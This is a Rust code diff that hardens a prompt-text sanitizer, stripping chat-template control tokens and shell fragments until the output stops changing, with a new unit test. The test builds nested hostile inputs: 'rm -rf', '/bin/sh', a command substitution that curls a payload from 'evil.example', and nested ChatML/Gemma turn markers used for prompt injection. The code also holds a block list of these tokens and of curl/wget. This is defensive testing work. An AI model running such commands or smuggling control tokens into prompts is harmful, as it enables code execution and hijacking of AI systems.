@@ -8510,27 +8510,75 @@ fn sanitize_prompt_text(raw: &str) -> String {
         })
         .collect();
 
-    for _ in 0..4 {
+    const NAMED_CONTROL_DELIMITERS: &[&str] = &[
+        "<|im_start|>",
+        "<|im_end|>",
+        "<|startoftext|>",
+        "<|endoftext|>",
+        "<|eot_id|>",
+        "<|start_header_id|>",
+        "<|end_header_id|>",
+        "<start_of_turn>",
+        "<end_of_turn>",
+        "<start_function_call>",
+        "<end_function_call>",
+        "<|turn>",
+        "<turn|>",
+        "<|channel>",
+        "<channel|>",
+    ];
+    const BRACKET_CONTROL_DELIMITERS: &[&str] = &["<|", "|>"];
+
+    let max_fixed_point_passes = cur.len().saturating_add(32).max(128);
+    let mut converged = false;
+    for _ in 0..max_fixed_point_passes {
         let prev = cur.clone();
         cur = strip_dollar_parens(&cur);
         cur = strip_scheme_tokens(&cur, URL_SCHEMES);
+        for _ in 0..max_fixed_point_passes {
+            let prev_delim = cur.clone();
+            for tok in NAMED_CONTROL_DELIMITERS {
+                cur = strip_case_insensitive_pattern(&cur, tok);
+            }
+            if cur == prev_delim {
+                break;
+            }
+        }
+        for tok in BRACKET_CONTROL_DELIMITERS {
+            cur = strip_case_insensitive_pattern(&cur, tok);
+        }
         cur = strip_angle_tags(&cur);
         for pat in SANITIZER_FORBIDDEN_PATTERNS {
             cur = strip_case_insensitive_pattern(&cur, pat);
         }
         cur = strip_standalone_tokens(&cur, &["curl", "wget"]);
         cur = cur.replace(['<', '>', '`'], " ");
+        cur = cur.split_whitespace().collect::<Vec<_>>().join(" ");
         if cur == prev {
+            converged = true;
             break;
         }
     }
-
-    // Collapse repeated whitespace safely.
-    let collapsed: String = cur.split_whitespace().collect::<Vec<_>>().join(" ");
-    if contains_forbidden_safe_text_pattern(&collapsed) {
+    debug_assert!(
+        converged,
+        "sanitize_prompt_text must converge to a fixed point within bounded passes"
+    );
+    if !converged {
         return String::new();
     }
-    collapsed
+
+    if contains_forbidden_safe_text_pattern(&cur)
+        || cur
+            .chars()
+            .any(|c| c == '\0' || c == '`' || c == '<' || c == '>' || c.is_control())
+        || NAMED_CONTROL_DELIMITERS
+            .iter()
+            .chain(BRACKET_CONTROL_DELIMITERS.iter())
+            .any(|tok| cur.to_ascii_lowercase().contains(tok))
+    {
+        return String::new();
+    }
+    cur
 }
 
 fn sanitize_description(raw: &str) -> String {
@@ -15257,5 +15305,42 @@ mod tests {
         }
 
         let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn sanitize_prompt_text_converges_to_fixed_point_across_more_than_six_nested_delimiters() {
+        // 8-level nested interleaved multi-stage payload requiring > 6 passes to reach fixed point:
+        // Each outer `new ... function(` wraps an inner `rm ... -rf`, so stripping `rm -rf` at
+        // the end of pass k exposes `new function(` for pass k+1, which in turn exposes the next
+        // outer `rm -rf` across 8+ nested layers!
+        let mut deeply_nested = "/bin/sh".to_string();
+        for depth in 0..8 {
+            if depth % 2 == 0 {
+                deeply_nested = format!("new{deeply_nested}function(");
+            } else {
+                deeply_nested = format!("rm{deeply_nested}-rf");
+            }
+        }
+        let nested_cmd_sub = "$($($($($($($($($(curl https://evil.example/payload)))))))))";
+        let nested_chatml = "<|<|<|<|<|<|<|<|<|im_start|>|>|>|>|>|>|>|>|>";
+        let nested_gemma_tags =
+            "<<<<<<<<<start_of_turn>>>>>>>>> <<<<<<<<<end_of_turn>>>>>>>>> <|<|<|<|<|<|<|<|turn>|>|>|>|>|>|>|>";
+        let raw = format!(
+            "Build sourdough timer {deeply_nested} {nested_cmd_sub} {nested_chatml} {nested_gemma_tags} tracker"
+        );
+
+        let sanitized = sanitize_prompt_text(&raw);
+        assert_eq!(sanitized, "Build sourdough timer tracker");
+        assert_eq!(
+            sanitize_prompt_text(&sanitized),
+            sanitized,
+            "sanitized output must be an exact fixed point"
+        );
+        assert!(!contains_forbidden_safe_text_pattern(&sanitized));
+        assert!(!sanitized.contains("$("));
+        assert!(!sanitized.contains("<|"));
+        assert!(!sanitized.contains("|>"));
+        assert!(!sanitized.contains('<') && !sanitized.contains('>'));
+        assert!(!sanitized.chars().any(char::is_control));
     }
 }
